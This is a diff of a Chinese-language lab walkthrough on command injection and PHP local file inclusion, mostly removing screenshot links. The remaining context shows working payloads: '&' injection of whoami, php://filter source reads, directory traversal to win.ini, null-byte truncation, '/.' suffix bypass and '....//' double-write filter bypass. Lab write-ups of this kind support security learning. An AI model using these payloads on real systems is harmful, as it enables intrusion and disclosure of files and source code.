@@ -57,10 +57,6 @@ system("/usr/bin/whois " . $_GET["domain"]);
 - payload：`?domain=127.0.0.1+%26+whoami`，`+` 是空格，`%26` 是 `&`
 - nslookup 先返回 `Address: 198.18.0.2`，随后的 `whoami` 输出 `q\25903`
 
-![CMD-3 页面提示](cmd3-page.png)
-
-![CMD-3 拼接 whoami](cmd3-whoami.png)
-
 ### CMD-4：whois POST 参数拼接
 
 - 页面提示 `will exec 'whois' with the arg specified in the POST parameter "domain"`
@@ -95,12 +91,6 @@ system("whois -h " . $_GET["server"] . " " . $_GET["domain"]);
 - 拼接后的命令：`whois -h 1 & whoami example.com`，`&` 让后面的 `whoami` 独立执行
 - 参数之间用 `&` 分隔，命令里的 `&` 必须 URL 编码成 `%26`，否则会被当成第三个参数；空格写成 `%20`
 
-![CMD-5 抓包看到隐藏字段 server](cmd5-request.png)
-
-![CMD-5 Burp 重放响应](cmd5-burp.png)
-
-![CMD-5 HackBar 发送并执行 whoami](cmd5-whoami.png)
-
 ### CMD-6：隐藏参数 server（POST）
 
 - 同 CMD-5，提交方式改为 POST
@@ -117,10 +107,6 @@ system("whois -h " . $_POST["server"] . " " . $_POST["domain"]);
 domain=example.com&server=whois.publicinterestregistry.net %26 whoami
 ```
 
-![CMD-6 Burp 修改 POST body](cmd6-burp.png)
-
-![CMD-6 HackBar POST 提交](cmd6-post.png)
-
 ## 2. 文件包含
 
 ### LFI-1：目录穿越与伪协议读文件
@@ -136,10 +122,6 @@ include($_GET["page"]);
 - **跨盘读取**
   - 绝对路径：`?page=C:\windows\win.ini`
   - PHP 伪协议：`?page=php://filter/resource=C:\windows\win.ini`
-- 读到 `win.ini` 内容：
-
-![LFI-1 读 win.ini](lfi1-winini.png)
-
 - 读源码需要 filter 编码：
 
 ```text
@@ -168,9 +150,6 @@ include("includes/".$_GET['library'].".php");
   - 相对路径默认在当前盘解析，靶场在 C 盘，`../` 退到根目录后 `windows/win.ini` 就是 `C:\windows\win.ini`，不写盘符也能跨目录读到
   - 加盘符后路径变成 `includes/C:...`，`includes/` 后跟冒号是非法目录名，反而报错
 - 读靶场源码做不到：前面固定拼了 `includes/`，`php://filter` 伪协议必须出现在路径开头，被前缀挡住
-- 读到 `win.ini`：
-
-![LFI-2 空字节截断](lfi2-nullbyte.png)
 
 ### LFI-3：`/.` 绕过后缀检查
 
@@ -192,9 +171,7 @@ else
 ```
 
 - `/.` 表示当前目录，路径仍指向 `index.php`，但字面上末尾 4 个字符不是 `.php`，检查通过
-- 回显 base64，解码得到源码：
-
-![LFI-3 读源码](lfi3-filter.png)
+- 回显 base64，解码即得源码
 
 ### LFI-4：前后拼接下的空字节截断
 
@@ -210,8 +187,6 @@ include('includes/class_'.addslashes($_GET['class']).'.php');
 - 路径里的 `class_..` 是不存在的目录，会被跳过继续向后解析，`../` 仍然能逐级上跳
 - 本地环境问题：`%00` 被 `addslashes` 转义成 `\0`，截断失效；修复后成功
 - payload：`?class=../../../../../../../../../../../../windows/win.ini%00`
-
-![LFI-4 空字节截断](lfi4-nullbyte.png)
 
 ### LFI-5：str_replace 双写绕过
 
@@ -232,8 +207,6 @@ include("pages/$file");
 ?file=....//....//....//....//....//....//....//....//windows/win.ini
 ```
 
-![LFI-5 双写绕过](lfi5-double-write.png)
-
 ### LFI-6：POST 包含与读源码
 
 - 页面提示 `will include the arg specified in the POST parameter "page"`
@@ -245,20 +218,12 @@ include($_POST["page"]);
 
 - 改为 POST 提交，HackBar 勾选 Use POST method
 - 直接读文件，body：`page=C:/windows/win.ini`
-
-![LFI-6 POST 读 win.ini](lfi6-post.png)
-
 - 读源码，body：`page=php://filter/read=convert.base64-encode/resource=index.php`，回显 base64
-
-![LFI-6 伪协议读源码](lfi6-filter.png)
 
 ### LFI-7：POST 空字节截断
 
 - 同 LFI-2，提交方式改为 POST，参数名 `library`，源码 `include("includes/".$_POST['library'].".php");`
 - POST body：`library=../../../../../../windows/win.ini%00`，`%00` 截断后面拼接的 `.php`
-- 读到 `win.ini`：
-
-![LFI-7 POST 空字节截断](lfi7-nullbyte.png)
 
 ### LFI-8：POST 后缀检查绕过
 
@@ -266,18 +231,11 @@ include($_POST["page"]);
 - POST body：`file=php://filter/read=convert.base64-encode/resource=index.php/.`
 - 末尾 `/.` 避开 `.php` 检查，回显 base64
 
-![LFI-8 POST 读源码](lfi8-filter.png)
-
 ### LFI-9：POST 空字节截断（前后拼接）
 
 - 同 LFI-4，提交方式改为 POST，参数名 `class`，源码 `include('includes/class_'.addslashes($_POST['class']).'.php');`
 - POST body：`class=../../../../../../../../../../../../windows/win.ini%00`，用 `%00` 截断 `.php` 后缀
-
-![LFI-9 构造请求](lfi9-request.png)
-
 - 换 `class=../../../../README.md%00` 读靶场根目录的 `README.md`，回显全文，说明包含成功
-
-![LFI-9 读 README 回显](lfi9-readme.png)
 
 ### LFI-10：POST 双写绕过
 
@@ -288,8 +246,6 @@ include($_POST["page"]);
 ```text
 file=....//....//....//....//....//....//....//....//windows/win.ini
 ```
-
-![LFI-10 POST 双写绕过](lfi10-double-write.png)
 
 ### LFI-11：隐藏参数 stylepath（POST）
 
@@ -311,19 +267,11 @@ include($_POST['stylepath']);
 - 同一个 input 写了两个 `name`，浏览器只取第一个 `style`，正常提交只有 `file=1&style=`，`stylepath` 一直没值
 - 请求里手动补 `stylepath=C:/windows/win.ini`，读到文件
 
-![LFI-11 抓包只有 style](lfi11-burp.png)
-
-![LFI-11 手动补 stylepath](lfi11-stylepath.png)
-
 ### LFI-12：隐藏参数 stylepath（GET）
 
 - 同 LFI-11，改为 GET 请求，后端源码 `include($_GET['stylepath']);`
 - 抓包只有 `?file=1&style=`，`stylepath` 同样是隐藏字段名
 - 手动改成 `?file=1&stylepath=C:/windows/win.ini`，回显 `win.ini`
-
-![LFI-12 抓包只有 style](lfi12-burp.png)
-
-![LFI-12 手动补 stylepath](lfi12-stylepath.png)
 
 ### LFI-13：GET 双写绕过
 
@@ -335,8 +283,6 @@ include($_POST['stylepath']);
 ?file=....//....//....//....//....//....//....//....//windows/win.ini
 ```
 
-![LFI-13 双写绕过](lfi13-double-write.png)
-
 ### LFI-14：POST 双写绕过
 
 - 同 LFI-13，改为 POST 提交，源码用 `$_POST['file']`
@@ -345,5 +291,3 @@ include($_POST['stylepath']);
 ```text
 file=....//....//....//....//....//....//....//....//windows/win.ini
 ```
-
-![LFI-14 POST 双写绕过](lfi14-post.png)
